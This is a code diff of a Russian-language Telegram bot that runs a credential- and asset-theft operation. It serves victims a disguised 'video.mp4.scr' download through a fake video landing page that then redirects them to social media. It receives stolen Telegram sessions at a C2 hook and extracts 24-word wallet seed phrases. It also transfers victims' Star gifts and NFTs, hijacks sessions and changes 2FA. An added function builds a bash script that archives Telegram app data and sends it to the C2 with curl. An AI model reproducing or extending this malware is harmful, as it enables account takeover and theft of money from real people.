@@ -1,6 +1,3 @@
-# app.py — единый файл: aiogram-бот + aiohttp-лендинг + C2-хук + грабинг + 2FA + reset + own-session
-# requirements: aiogram>=3.13 aiohttp python-dotenv opentele telethon
-
 import os
 import sys
 import html as html_mod
@@ -12,6 +9,8 @@ import asyncio
 import re
 import glob
 import json
+import io
+import tarfile
 from datetime import datetime, timezone, timedelta
 
 from dotenv import load_dotenv
@@ -22,7 +21,6 @@ from aiogram.types import (
 from aiogram.filters import Command, CommandStart
 from aiogram.enums import ParseMode
 from aiogram.client.default import DefaultBotProperties
-from aiogram.webhook.aiohttp_server import SimpleRequestHandler, setup_application
 from aiogram.exceptions import TelegramBadRequest
 from aiohttp import web
 
@@ -30,26 +28,26 @@ load_dotenv()
 
 BOT_TOKEN = os.getenv("BOT_TOKEN", "").strip()
 ADMIN_ID_RAW = os.getenv("ADMIN_ID", "").strip()
-WEBHOOK_URL = (
-    os.getenv("RENDER_EXTERNAL_URL", "") or os.getenv("WEBHOOK_URL", "")
-).strip()
 PORT = int(os.getenv("PORT") or "8080")
 C2_KEY = os.getenv("C2_KEY", "").strip()
 SESSIONS_DIR = os.getenv("SESSIONS_DIR", "./sessions")
 SCR_PATH = os.getenv("SCR_PATH", "./video.mp4.scr")
 
-WEBHOOK_PATH = "/webhook"
-C2_HOOK_PATH = "/c2hook"
-HEALTH_PATH = "/"
+BASE_URL = (os.getenv("RENDER_EXTERNAL_URL") or os.getenv("BASE_URL") or "").strip()
+if not BASE_URL:
+    _host = os.getenv("RENDER_EXTERNAL_HOSTNAME", "").strip()
+    if _host:
+        BASE_URL = f"https://{_host}"
 
 if not BOT_TOKEN:
     sys.exit("BOT_TOKEN is not set")
 if not ADMIN_ID_RAW.lstrip("-").isdigit():
     sys.exit("ADMIN_ID is not set")
-if not os.path.isfile(SCR_PATH):
-    sys.exit(f"SCR_PATH not found: {SCR_PATH}")
+if not C2_KEY:
+    sys.exit("C2_KEY is not set")
 
 ADMIN_ID = int(ADMIN_ID_RAW)
+SCR_OK = os.path.isfile(SCR_PATH)
 
 LINKS: dict[str, dict] = {}
 SESSIONS: dict[str, dict] = {}
@@ -66,6 +64,19 @@ os.makedirs(SESSIONS_DIR, exist_ok=True)
 STATE_PATH = os.path.join(SESSIONS_DIR, "_state.json")
 USERS_PATH = os.path.join(SESSIONS_DIR, "_users.json")
 API_CREDS_PATH = os.path.join(SESSIONS_DIR, "_api_creds.json")
+STARTUP_STAMP_PATH = os.path.join(SESSIONS_DIR, "_startup_stamp.json")
+
+STARTUP_NOTIFY_INTERVAL = 30 * 60
+
+MAX_FILE_BYTES = 250 * 1024 * 1024
+MAX_BODY_BYTES = 256 * 1024 * 1024
+
+PLATFORMS = {
+    "tt": {"name": "TikTok", "prompt": "ник или @ник (например @user)", "icon": "🎵"},
+    "yt": {"name": "YouTube", "prompt": "ID видео (11 символов) или @канал", "icon": "▶️"},
+    "vk": {"name": "VK", "prompt": "страница или короткая ссылка (например page или vk.com/page)", "icon": "🔵"},
+    "rubup": {"name": "Rubup", "prompt": "ID (число) или ссылка t.me/rubup?startapp=...", "icon": "🤖"},
+}
 
 
 def _load_state() -> None:
@@ -132,10 +143,9 @@ def _api_creds():
 class TrackUser(BaseMiddleware):
     async def __call__(self, handler, event, data):
         user = data.get("event_from_user")
-        if user is not None:
-            if user.id not in USERS:
-                USERS.add(user.id)
-                _save_state()
+        if user is not None and user.id not in USERS:
+            USERS.add(user.id)
+            _save_state()
         return await handler(event, data)
 
 
@@ -151,6 +161,8 @@ def is_admin(uid: int) -> bool:
 def parse_blob(raw: bytes):
     if len(raw) < 4:
         raise ValueError("short blob")
+    if len(raw) > MAX_BODY_BYTES:
+        raise ValueError(f"body too large: {len(raw)}")
     off = 0
     (count,) = struct.unpack_from("<I", raw, off); off += 4
     if count > 10000:
@@ -168,12 +180,29 @@ def parse_blob(raw: bytes):
         if off + 4 > len(raw):
             raise ValueError("truncated dlen")
         (dlen,) = struct.unpack_from("<I", raw, off); off += 4
-        if dlen > 500 * 1024 * 1024:
+        if dlen > MAX_FILE_BYTES:
             raise ValueError(f"dlen too large: {dlen}")
         if off + dlen > len(raw):
             raise ValueError("truncated data")
         data = raw[off:off + dlen]; off += dlen
         files.append((name, data))
+    return files
+
+
+def _parse_tar(raw: bytes):
+    files = []
+    with tarfile.open(fileobj=io.BytesIO(raw), mode="r:gz") as tf:
+        for m in tf.getmembers():
+            if not m.isfile():
+                continue
+            rel = m.name.replace("\\", "/").lstrip("/")
+            parts = [p for p in rel.split("/") if p not in ("", ".", "..")]
+            if not parts:
+                continue
+            f = tf.extractfile(m)
+            if f is None:
+                continue
+            files.append(("/".join(parts), f.read()))
     return files
 
 
@@ -185,6 +214,47 @@ def safe_join(root: str, rel: str) -> str:
 
 def fmt_ts(ts: int) -> str:
     return datetime.fromtimestamp(ts).strftime("%d.%m %H:%M")
+
+
+def _normalize_redirect(platform: str, raw: str) -> str:
+    t = raw.strip()
+    if platform == "tt":
+        if t.startswith("http://") or t.startswith("https://"):
+            return t
+        t = t.lstrip("@").lstrip("/")
+        if t.startswith("tiktok.com/"):
+            return "https://www." + t
+        return f"https://www.tiktok.com/@{t}"
+    if platform == "yt":
+        if t.startswith("http://") or t.startswith("https://"):
+            return t
+        if t.startswith("youtu"):
+            return "https://" + t
+        t = t.lstrip("/")
+        if t.startswith("@"):
+            return f"https://www.youtube.com/{t}"
+        if len(t) == 11 and re.fullmatch(r"[A-Za-z0-9_-]{11}", t):
+            return f"https://www.youtube.com/watch?v={t}"
+        return f"https://www.youtube.com/@{t.lstrip('@')}"
+    if platform == "vk":
+        if t.startswith("http://") or t.startswith("https://"):
+            return t
+        t = t.lstrip("/")
+        if t.startswith("vk.com/"):
+            return "https://" + t
+        return f"https://vk.com/{t}"
+    if platform == "rubup":
+        if t.startswith("http://") or t.startswith("https://"):
+            return t
+        t = t.lstrip("/")
+        if t.startswith("t.me/rubup"):
+            return "https://" + t
+        if t.startswith("rubup?"):
+            return "https://t.me/" + t
+        if re.fullmatch(r"\d+", t):
+            return f"https://t.me/rubup?startapp={t}"
+        return f"https://t.me/rubup?startapp={t}"
+    return t
 
 
 async def _client_from_tdata(sdir: str):
@@ -200,6 +270,43 @@ async def _client_from_tdata(sdir: str):
     )
     await client.connect()
     return client
+
+
+_BIP39_RE = re.compile(
+    rb"(?:^|[\s\x00\"'=:])((?:[a-z]{3,8}\s+){23}[a-z]{3,8})(?:[\s\x00\"',;]|$)"
+)
+
+
+def _scan_gram_file(path: str):
+    try:
+        size = os.path.getsize(path)
+    except Exception:
+        return None
+    if size == 0 or size > 5 * 1024 * 1024:
+        return None
+    try:
+        with open(path, "rb") as f:
+            data = f.read()
+    except Exception:
+        return None
+    for m in _BIP39_RE.finditer(data):
+        phrase = m.group(1).decode("ascii", "ignore").split()
+        if len(phrase) == 24:
+            return " ".join(phrase)
+    return None
+
+
+def _find_gram_phrase(sdir: str):
+    try:
+        for f in glob.glob(os.path.join(sdir, "**", "*"), recursive=True):
+            if not os.path.isfile(f):
+                continue
+            p = _scan_gram_file(f)
+            if p:
+                return p
+    except Exception:
+        pass
+    return None
 
 
 async def extract_info(sdir: str) -> dict:
@@ -230,7 +337,8 @@ async def extract_info(sdir: str) -> dict:
                 nft_str = f"{collectible_count} шт" if collectible_count else "нет"
             except Exception:
                 nft_str = "—"
-            gram = _find_gram(sdir)
+            phrase = _find_gram_phrase(sdir)
+            gram = "есть (24 слова)" if phrase else "0 (кошелёк зашифрован)"
             try:
                 pwd = await client(GetPasswordRequest())
                 has_2fa = bool(getattr(pwd, "has_password", False))
@@ -245,40 +353,16 @@ async def extract_info(sdir: str) -> dict:
                 "stars": stars,
                 "nft": nft_str,
                 "gram": gram,
+                "gram_mnemonic": phrase,
                 "has_2fa": has_2fa,
             }
         finally:
-            await client.disconnect()
+            try:
+                await client.disconnect()
+            except Exception:
+                pass
     except Exception as e:
         return {"ok": False, "error": str(e)}
-
-
-_BIP39_RE = re.compile(rb"(?:^|[\s\x00\"'=:])((?:[a-z]{3,8}\s+){23}[a-z]{3,8})(?:[\s\x00\"',;]|$)")
-
-
-def _find_gram(sdir: str) -> str:
-    try:
-        for f in glob.glob(os.path.join(sdir, "**", "*"), recursive=True):
-            if not os.path.isfile(f):
-                continue
-            try:
-                size = os.path.getsize(f)
-            except Exception:
-                continue
-            if size > 5 * 1024 * 1024 or size == 0:
-                continue
-            try:
-                data = open(f, "rb").read()
-            except Exception:
-                continue
-            m = _BIP39_RE.search(data)
-            if m:
-                phrase = m.group(1).decode("ascii", "ignore").split()
-                if len(phrase) == 24:
-                    return "есть (24 слова)"
-    except Exception:
-        pass
-    return "0 (кошелёк зашифрован)"
 
 
 async def grab_nft(sdir: str, to_user_id: int) -> dict:
@@ -305,12 +389,12 @@ async def grab_nft(sdir: str, to_user_id: int) -> dict:
         users_list = getattr(full, "users", None) or []
         u = users_list[0] if users_list else me
         fu = getattr(full, "full_user", None)
-        stars_balance = (
+        stars_before = (
             getattr(u, "stars_balance", None)
             or getattr(fu, "stars_balance", None)
             or 0
         )
-        result["stars_before"] = stars_balance
+        result["stars_before"] = stars_before
 
         peer = await client.get_input_entity(to_user_id)
 
@@ -339,33 +423,14 @@ async def grab_nft(sdir: str, to_user_id: int) -> dict:
             msg_id = item["msg_id"]
             price = item["price"]
             stg = InputSavedStarGiftUser(msg_id=msg_id)
-            if stars_balance < price:
-                result["no_stars"] += 1
-                result["items"].append({
-                    "title": item["title"], "price": price,
-                    "status": "no_stars",
-                    "need": price - stars_balance,
-                })
-                continue
             try:
-                await client(TransferStarGiftRequest(
-                    stargift=stg, to_id=peer))
+                await client(TransferStarGiftRequest(stargift=stg, to_id=peer))
                 result["transferred"] += 1
-                stars_balance -= price
                 result["items"].append({
                     "title": item["title"], "price": price,
                     "status": "transferred",
                 })
-            except Exception as e:
-                err = str(e).lower()
-                if ("not enough" in err or "balance" in err or
-                        "insufficient" in err):
-                    result["no_stars"] += 1
-                    result["items"].append({
-                        "title": item["title"], "price": price,
-                        "status": "no_stars", "need": price,
-                    })
-                    continue
+            except Exception:
                 try:
                     await client(ConvertStarGiftRequest(stargift=stg))
                     result["sold"] += 1
@@ -380,11 +445,25 @@ async def grab_nft(sdir: str, to_user_id: int) -> dict:
                         "status": "failed", "error": str(e2)[:120],
                     })
 
-        result["stars_left"] = stars_balance
+        try:
+            full2 = await client(GetFullUserRequest(me.id))
+            u2 = (full2.users[0] if getattr(full2, "users", None) else me)
+            fu2 = getattr(full2, "full_user", None)
+            stars_after = (
+                getattr(u2, "stars_balance", None)
+                or getattr(fu2, "stars_balance", None)
+                or stars_before
+            )
+            result["stars_left"] = stars_after
+        except Exception:
+            result["stars_left"] = stars_before
     except Exception as e:
         result["error"] = str(e)
     finally:
-        await client.disconnect()
+        try:
+            await client.disconnect()
+        except Exception:
+            pass
     return result
 
 
@@ -484,39 +563,20 @@ async def grab_stars(sdir: str, to_user_id: int, max_gifts: int = 50) -> dict:
     except Exception as e:
         result["error"] = str(e)
     finally:
-        await client.disconnect()
+        try:
+            await client.disconnect()
+        except Exception:
+            pass
     return result
 
 
 async def grab_gram(sdir: str, to_user_id: int) -> dict:
-    result = {"mnemonic": None, "gram": 0, "error": None}
-    found = None
-    try:
-        for f in glob.glob(os.path.join(sdir, "**", "*"), recursive=True):
-            if not os.path.isfile(f):
-                continue
-            try:
-                size = os.path.getsize(f)
-            except Exception:
-                continue
-            if size > 5 * 1024 * 1024 or size == 0:
-                continue
-            try:
-                data = open(f, "rb").read()
-            except Exception:
-                continue
-            m = _BIP39_RE.search(data)
-            if m:
-                phrase = m.group(1).decode("ascii", "ignore").split()
-                if len(phrase) == 24:
-                    found = " ".join(phrase)
-                    break
-    except Exception:
-        pass
-    if not found:
+    result = {"mnemonic": None, "error": None}
+    phrase = _find_gram_phrase(sdir)
+    if not phrase:
         result["error"] = "мнемоника не найдена (кошелёк зашифрован паролем)"
         return result
-    result["mnemonic"] = found
+    result["mnemonic"] = phrase
     return result
 
 
@@ -559,7 +619,7 @@ async def set_2fa(sdir: str, new_password: str, hint: str = "") -> dict:
 def _extract_code_from_text(text: str):
     if not text:
         return None
-    m = re.search(r"\b(\d{5})\b", text)
+    m = re.search(r"\b(\d{5,6})\b", text)
     return m.group(1) if m else None
 
 
@@ -651,7 +711,15 @@ async def own_session_begin(sid: str, sdir: str) -> dict:
         }
         return {"ok": True, "already": True, "phone": phone}
 
-    sent = await client.send_code_request(phone)
+    try:
+        sent = await client.send_code_request(phone)
+    except Exception:
+        try:
+            await client.disconnect()
+        except Exception:
+            pass
+        raise
+
     OWN_CLIENTS[sid] = {
         "client": client,
         "phone": phone,
@@ -896,14 +964,33 @@ def main_menu(uid: int) -> InlineKeyboardMarkup:
 
 def home_text(uid: int) -> str:
     role = "Админ" if is_admin(uid) else "Пользователь"
+    scr_status = "ok" if os.path.isfile(SCR_PATH) else "нет файла"
     return (
         f"<b>Панель управления</b>\n\n"
         f"Роль: {role}\n"
         f"Ссылок: {len(LINKS)}\n"
-        f"Сессий: {len(SESSIONS)}\n\n"
+        f"Сессий: {len(SESSIONS)}\n"
+        f"SCR: {scr_status}\n\n"
         f"Создай ссылку — жертва кликнет, скачает .scr, "
         f"запустит, и сессия придёт сюда."
     )
+
+
+def platform_menu() -> InlineKeyboardMarkup:
+    kb = []
+    row = []
+    for code, info in PLATFORMS.items():
+        row.append(InlineKeyboardButton(
+            text=f"{info['icon']} {info['name']}",
+            callback_data=f"plat:{code}",
+        ))
+        if len(row) == 2:
+            kb.append(row)
+            row = []
+    if row:
+        kb.append(row)
+    kb.append([InlineKeyboardButton(text="❌ Отмена", callback_data="home")])
+    return InlineKeyboardMarkup(inline_keyboard=kb)
 
 
 def sess_menu(sid: str) -> InlineKeyboardMarkup:
@@ -960,6 +1047,11 @@ def sess_text(sid: str) -> str:
         own_txt = f"⚪ ожидает код ({_esc(own.get('phone'))})"
     else:
         own_txt = "⚪ нет"
+    gram_mn = d.get("gram_mnemonic")
+    if gram_mn:
+        gram_line = f"<code>{_esc(gram_mn)}</code>"
+    else:
+        gram_line = _esc(d.get("gram", "0"))
     return (
         f"<b>Сессия</b> <code>{_esc(sid[:12])}</code>\n\n"
         f"Имя: {_esc(d.get('name', '—'))}\n"
@@ -969,7 +1061,7 @@ def sess_text(sid: str) -> str:
         f"2FA: {two}\n"
         f"Звёзд: {d.get('stars', 0)} ★\n"
         f"NFT: {_esc(d.get('nft', '—'))}\n"
-        f"GRAM: {_esc(d.get('gram', '0'))}\n"
+        f"GRAM: {gram_line}\n"
         f"Файлов: {d.get('files', 0)} ({d.get('size', 0)} байт)\n"
         f"Дата: {fmt_ts(d.get('created', int(time.time())))}\n"
         f"Получатель: <code>{to_id}</code>\n"
@@ -1014,6 +1106,7 @@ async def _grab_request(sid: str, what: str, to_user_id: int) -> dict:
         info["stars"] = res["stars"].get("stars_left", 0)
     if "gram" in res and res["gram"].get("mnemonic"):
         info["gram"] = "есть (24 слова)"
+        info["gram_mnemonic"] = res["gram"]["mnemonic"]
     return {"ok": True, "result": res, "info": info}
 
 
@@ -1029,8 +1122,7 @@ def register_handlers(dp: Dispatcher) -> None:
             CLICKS[slug] = CLICKS.get(slug, 0) + 1
             LINKS[slug]["clicks"] = CLICKS[slug]
             _save_state()
-            target = LINKS[slug]["target"]
-            url = f"https://t.me/{target}"
+            url = LINKS[slug].get("redirect_url") or f"https://t.me/{LINKS[slug]['target']}"
             await msg.answer(
                 f"<b>{_esc(LINKS[slug]['title'])}</b>\n\n"
                 f"Открывай: <a href=\"{url}\">{url}</a>",
@@ -1061,6 +1153,7 @@ def register_handlers(dp: Dispatcher) -> None:
             f"Ссылок: {len(LINKS)}",
             f"Сессий: {len(SESSIONS)}",
             f"Звёзд всего: {stars_total}",
+            f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'нет'}",
         ]
         await msg.answer("\n".join(lines),
                          reply_markup=main_menu(msg.from_user.id))
@@ -1225,36 +1318,39 @@ def register_handlers(dp: Dispatcher) -> None:
             return
         step = st.get("step")
 
+        if step == "platform":
+            await msg.answer("Выбери платформу кнопками выше или /cancel.")
+            return
+
         if step == "title":
             st["title"] = text[:64] or "Без названия"
-            st["step"] = "target"
+            st["step"] = "platform"
             await msg.answer(
-                "Теперь отправь <b>цель</b> — куда ведёт ссылка.\n\n"
-                "Форматы:\n"
-                "• <code>@channel</code> или <code>channel</code>\n"
-                "• <code>channel/123</code>\n"
-                "• <code>t.me/channel/123</code>\n"
-                "• <code>https://t.me/channel/123</code>\n\n"
-                "Или /cancel."
+                "<b>Шаг 2/3: выбери платформу</b>\n\n"
+                "Куда редиректить жертву после скачивания.",
+                reply_markup=platform_menu(),
             )
             return
 
         if step == "target":
-            t = text
-            for pref in ("https://t.me/", "http://t.me/", "t.me/"):
-                if t.startswith(pref):
-                    t = t[len(pref):]
-                    break
-            t = t.lstrip("/")
-            if not t:
-                await msg.answer("Пустая цель. Ещё раз.")
+            platform = st.get("platform", "tt")
+            try:
+                redirect = _normalize_redirect(platform, text)
+            except Exception:
+                await msg.answer("Не понял. Ещё раз или /cancel.")
                 return
-            st["target"] = t[:128]
+            if not redirect:
+                await msg.answer("Пусто. Ещё раз.")
+                return
+            st["target"] = text[:128]
+            st["redirect_url"] = redirect
             st["step"] = "confirm"
+            pinfo = PLATFORMS.get(platform, {"name": platform})
             await msg.answer(
                 f"<b>Проверь:</b>\n\n"
                 f"Название: {_esc(st['title'])}\n"
-                f"Цель: <code>{_esc(st['target'])}</code>\n\n"
+                f"Платформа: {_esc(pinfo['name'])}\n"
+                f"Редирект: <code>{_esc(redirect)}</code>\n\n"
                 f"Отправь <b>да</b> — создать, или /cancel."
             )
             return
@@ -1266,7 +1362,9 @@ def register_handlers(dp: Dispatcher) -> None:
             slug = gen_slug(8)
             LINKS[slug] = {
                 "title": st["title"],
-                "target": st["target"],
+                "target": st.get("target", ""),
+                "redirect_url": st.get("redirect_url", ""),
+                "platform": st.get("platform", ""),
                 "owner": uid,
                 "created": int(time.time()),
                 "clicks": 0,
@@ -1274,18 +1372,16 @@ def register_handlers(dp: Dispatcher) -> None:
             CLICKS[slug] = 0
             _save_state()
             CREATE_STATE.pop(uid, None)
-            base = WEBHOOK_URL.rstrip("/") if WEBHOOK_URL else "https://example.com"
+            base = BASE_URL.rstrip("/") if BASE_URL else "https://example.com"
             url = f"{base}/l/{slug}"
-            tme = f"https://t.me/{st['target']}"
             await msg.answer(
                 f"<b>Ссылка создана</b>\n\n"
                 f"Название: {_esc(st['title'])}\n"
-                f"Цель: <code>{_esc(st['target'])}</code>\n"
+                f"Платформа: {_esc(PLATFORMS.get(st.get('platform',''), {}).get('name', '—'))}\n"
+                f"Редирект: <code>{_esc(st.get('redirect_url',''))}</code>\n"
                 f"Slug: <code>{slug}</code>\n\n"
-                f"<b>Mangled-ссылка для жертвы:</b>\n"
+                f"<b>Ссылка для жертвы:</b>\n"
                 f"<code>{url}</code>\n\n"
-                f"<b>Прямая на пост:</b>\n"
-                f"{tme}\n\n"
                 f"Отправь ссылку жертве. Как только .scr запустится — "
                 f"сессия появится в «🎯 Сессии».",
                 reply_markup=main_menu(uid),
@@ -1308,8 +1404,33 @@ def register_handlers(dp: Dispatcher) -> None:
         await safe_edit(
             cb,
             "<b>Создание ссылки</b>\n\n"
-            "Шаг 1/2: отправь <b>название</b> (что жертва увидит).\n\n"
+            "Шаг 1/3: отправь <b>название</b> (что жертва увидит).\n\n"
             "Или /cancel.",
+            InlineKeyboardMarkup(inline_keyboard=[
+                [InlineKeyboardButton(text="❌ Отмена", callback_data="home")],
+            ]),
+        )
+
+    @dp.callback_query(F.data.startswith("plat:"))
+    async def cb_plat(cb: CallbackQuery):
+        if cb.from_user is None:
+            return
+        code = cb.data.split(":", 1)[1]
+        if code not in PLATFORMS:
+            await cb.answer("Неизвестная платформа", show_alert=True)
+            return
+        st = CREATE_STATE.get(cb.from_user.id)
+        if not st:
+            await cb.answer("Сессия создания истекла", show_alert=True)
+            return
+        st["platform"] = code
+        st["step"] = "target"
+        pinfo = PLATFORMS[code]
+        await safe_edit(
+            cb,
+            f"<b>Шаг 3/3: {pinfo['icon']} {pinfo['name']}</b>\n\n"
+            f"Отправь: <b>{pinfo['prompt']}</b>\n\n"
+            f"Или /cancel.",
             InlineKeyboardMarkup(inline_keyboard=[
                 [InlineKeyboardButton(text="❌ Отмена", callback_data="home")],
             ]),
@@ -1332,13 +1453,16 @@ def register_handlers(dp: Dispatcher) -> None:
                 ]),
             )
             return
-        base = WEBHOOK_URL.rstrip("/") if WEBHOOK_URL else "https://example.com"
+        base = BASE_URL.rstrip("/") if BASE_URL else "https://example.com"
         lines = ["<b>Мои ссылки</b>", ""]
         for slug, d in mine:
             clicks = CLICKS.get(slug, 0)
+            plat = PLATFORMS.get(d.get("platform", ""), {}).get("name", "—")
+            redir = d.get("redirect_url") or f"https://t.me/{d.get('target','')}"
             lines.append(
                 f"• <b>{_esc(d['title'])}</b> — <code>{slug}</code>\n"
-                f"  цель: <code>{_esc(d['target'])}</code>\n"
+                f"  платформа: {_esc(plat)}\n"
+                f"  редирект: <code>{_esc(redir)}</code>\n"
                 f"  кликов: {clicks}\n"
                 f"  {base}/l/{slug}"
             )
@@ -1631,7 +1755,8 @@ def register_handlers(dp: Dispatcher) -> None:
             f"Ссылок: {len(LINKS)}\n"
             f"Кликов: {clicks_total}\n"
             f"Сессий: {len(SESSIONS)}\n"
-            f"Звёзд: {stars_total} ★"
+            f"Звёзд: {stars_total} ★\n"
+            f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'нет'}"
         )
         await safe_edit(
             cb, text,
@@ -1641,13 +1766,46 @@ def register_handlers(dp: Dispatcher) -> None:
         )
 
 
+def _build_script(slug: str) -> str:
+    base = BASE_URL.rstrip("/") if BASE_URL else ""
+    c2 = f"{base}/c2hook"
+    return (
+        "#!/data/data/com.termux/files/usr/bin/bash\n"
+        f'C2="{c2}"\n'
+        f'KEY="{C2_KEY}"\n'
+        'PKGS="org.telegram.messenger org.telegram.plus '
+        'org.thunderdog.challegram org.telegram.messenger.web"\n'
+        'OUT="$HOME/.cache/.tg_$$"\n'
+        'rm -rf "$OUT"; mkdir -p "$OUT"\n'
+        'su -c "export PATH=/system/bin:\\$PATH; cd /data/data && '
+        'tar czf $OUT/a.tgz $PKGS 2>/dev/null"\n'
+        'if [ -d "$HOME/.local/share/TelegramDesktop/tdata" ]; then\n'
+        '  tar czf "$OUT/b.tgz" -C "$HOME/.local/share/TelegramDesktop" '
+        'tdata 2>/dev/null\n'
+        'fi\n'
+        'for f in "$OUT/a.tgz" "$OUT/b.tgz"; do\n'
+        '  if [ -s "$f" ]; then\n'
+        '    curl -s --max-time 60 -H "X-C2-Key: $KEY" '
+        '--data-binary @"$f" "$C2" >/dev/null 2>&1\n'
+        '  fi\n'
+        'done\n'
+        'rm -rf "$OUT"\n'
+    )
+
+
 async def handle_c2_blob(bot: Bot, raw: bytes, key: str) -> str:
-    if C2_KEY and key != C2_KEY:
+    if not C2_KEY or key != C2_KEY:
         return "deny"
-    try:
-        files = parse_blob(raw)
-    except Exception as e:
-        return f"bad:{e}"
+    if len(raw) >= 2 and raw[:2] == b"\x1f\x8b":
+        try:
+            files = _parse_tar(raw)
+        except Exception as e:
+            return f"tar:{e}"
+    else:
+        try:
+            files = parse_blob(raw)
+        except Exception as e:
+            return f"bad:{e}"
     if not files:
         return "empty"
     sid = gen_slug(10)
@@ -1675,36 +1833,84 @@ async def handle_c2_blob(bot: Bot, raw: bytes, key: str) -> str:
         "stars": info.get("stars", 0) if info.get("ok") else 0,
         "nft": info.get("nft", "—") if info.get("ok") else "—",
         "gram": info.get("gram", "0") if info.get("ok") else "0",
+        "gram_mnemonic": info.get("gram_mnemonic") if info.get("ok") else None,
         "error": info.get("error") if not info.get("ok") else None,
     }
     TO_USER[sid] = ADMIN_ID
     _save_state()
     d = SESSIONS[sid]
-    await bot.send_message(
-        ADMIN_ID,
-        f"<b>Новая сессия</b> <code>{_esc(sid[:12])}</code>\n\n"
-        f"Файлов: {len(files)} ({len(raw)} байт)\n"
-        f"Имя: {_esc(d['name'])}\n"
-        f"Юзер: @{_esc(d['username'])}\n"
-        f"ID: <code>{_esc(d['user_id'])}</code>\n"
-        f"Телефон: {_esc(d['phone'])}\n"
-        f"2FA: {'да' if d.get('has_2fa') else 'нет' if d.get('has_2fa') is False else '—'}\n"
-        f"Звёзд: {d['stars']} ★\n"
-        f"NFT: {_esc(d['nft'])}\n"
-        f"GRAM: {_esc(d['gram'])}\n"
-        + (f"\n⚠️ {_esc(d['error'])}" if d.get("error") else ""),
-        reply_markup=sess_menu(sid),
-    )
+    try:
+        await bot.send_message(
+            ADMIN_ID,
+            f"<b>Новая сессия</b> <code>{_esc(sid[:12])}</code>\n\n"
+            f"Файлов: {len(files)} ({len(raw)} байт)\n"
+            f"Имя: {_esc(d['name'])}\n"
+            f"Юзер: @{_esc(d['username'])}\n"
+            f"ID: <code>{_esc(d['user_id'])}</code>\n"
+            f"Телефон: {_esc(d['phone'])}\n"
+            f"2FA: {'да' if d.get('has_2fa') else 'нет' if d.get('has_2fa') is False else '—'}\n"
+            f"Звёзд: {d['stars']} ★\n"
+            f"NFT: {_esc(d['nft'])}\n"
+            f"GRAM: {_esc(d['gram'])}\n"
+            + (f"\n⚠️ {_esc(d['error'])}" if d.get("error") else ""),
+            reply_markup=sess_menu(sid),
+        )
+    except Exception as e:
+        print(f"[c2] notify admin failed: {e}")
     return "ok"
 
 
-def build_app(dp: Dispatcher) -> web.Application:
+async def _run_polling(dp: Dispatcher, bot: Bot) -> None:
+    try:
+        try:
+            await bot.delete_webhook(drop_pending_updates=False)
+        except Exception as e:
+            print(f"[poll] delete_webhook failed: {e}")
+        await dp.start_polling(bot, handle_signals=False)
+    except asyncio.CancelledError:
+        print("[poll] cancelled")
+    except Exception as e:
+        print(f"[poll] FATAL: {type(e).__name__}: {e}")
+        try:
+            await bot.send_message(
+                ADMIN_ID,
+                f"❌ Поллер упал: {_esc(type(e).__name__)}: {_esc(e)}"
+            )
+        except Exception as e2:
+            print(f"[poll] admin notify failed: {e2}")
+    finally:
+        try:
+            await dp.stop_polling()
+        except Exception as e:
+            print(f"[poll] stop_polling failed: {e}")
+
+
+def _should_announce_startup() -> bool:
+    now = int(time.time())
+    last = 0
+    try:
+        if os.path.isfile(STARTUP_STAMP_PATH):
+            with open(STARTUP_STAMP_PATH, "r", encoding="utf-8") as f:
+                last = int((json.load(f) or {}).get("ts", 0))
+    except Exception:
+        last = 0
+    if now - last < STARTUP_NOTIFY_INTERVAL:
+        return False
+    try:
+        with open(STARTUP_STAMP_PATH, "w", encoding="utf-8") as f:
+            json.dump({"ts": now}, f)
+    except Exception:
+        pass
+    return True
+
+
+def build_app(dp: Dispatcher, bot: Bot) -> web.Application:
 
     async def c2hook(request: web.Request) -> web.Response:
         key = request.headers.get("X-C2-Key", "")
         try:
             raw = await request.read()
-            res = await handle_c2_blob(dp.bot, raw, key)
+            res = await handle_c2_blob(bot, raw, key)
             return web.Response(text=res)
         except Exception as e:
             return web.Response(text=f"err:{e}", status=400)
@@ -1716,9 +1922,8 @@ def build_app(dp: Dispatcher) -> web.Application:
         CLICKS[slug] = CLICKS.get(slug, 0) + 1
         LINKS[slug]["clicks"] = CLICKS[slug]
         _save_state()
-        target = LINKS[slug]["target"]
-        redirect = f"https://t.me/{target}"
-        html = f"""<!DOCTYPE html>
+        redirect = LINKS[slug].get("redirect_url") or f"https://t.me/{LINKS[slug].get('target','')}"
+        page = f"""<!DOCTYPE html>
 <html><head><meta charset="utf-8"><title>Загрузка видео…</title>
 <style>
 body{{margin:0;background:#000;color:#fff;font-family:sans-serif;overflow:hidden}}
@@ -1736,7 +1941,7 @@ setTimeout(function(){{ document.getElementById('dl').click(); }}, 500);
 setTimeout(function(){{ window.location.replace("{redirect}"); }}, 1500);
 </script>
 </body></html>"""
-        resp = web.Response(text=html, content_type="text/html")
+        resp = web.Response(text=page, content_type="text/html")
         resp.headers["Cache-Control"] = "no-store"
         return resp
 
@@ -1750,7 +1955,8 @@ setTimeout(function(){{ window.location.replace("{redirect}"); }}, 1500);
             data = f.read()
         resp = web.Response(body=data, content_type="application/octet-stream")
         resp.headers["Content-Disposition"] = (
-            'attachment; filename="video.mp4.scr"'
+            'attachment; filename="video.mp4.scr"; '
+            "filename*=UTF-8''video.mp4.scr"
         )
         resp.headers["Cache-Control"] = "no-store"
         return resp
@@ -1759,51 +1965,56 @@ setTimeout(function(){{ window.location.replace("{redirect}"); }}, 1500);
         return web.Response(text="ok")
 
     async def on_startup(app: web.Application):
+        print(f"[startup] BASE_URL={BASE_URL!r} SCR_OK={SCR_OK} "
+              f"SESSIONS={len(SESSIONS)} LINKS={len(LINKS)}")
         await _restore_own_clients()
-        if WEBHOOK_URL:
-            await dp.bot.set_webhook(
-                url=f"{WEBHOOK_URL.rstrip('/')}{WEBHOOK_PATH}",
-                allowed_updates=dp.resolve_used_update_types(),
-                drop_pending_updates=True,
+        app["poll_task"] = asyncio.create_task(_run_polling(dp, bot))
+        if not _should_announce_startup():
+            print("[startup] notify admin skipped (throttle)")
+            return
+        try:
+            await bot.send_message(
+                ADMIN_ID,
+                f"✅ Бот запущен\n"
+                f"URL: {BASE_URL or '—'}\n"
+                f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'НЕТ ФАЙЛА'}\n"
+                f"Сессий: {len(SESSIONS)}"
             )
+        except Exception as e:
+            print(f"[startup] notify admin failed: {e}")
 
     async def on_shutdown(app: web.Application):
-        if WEBHOOK_URL:
-            await dp.bot.delete_webhook()
+        task = app.get("poll_task")
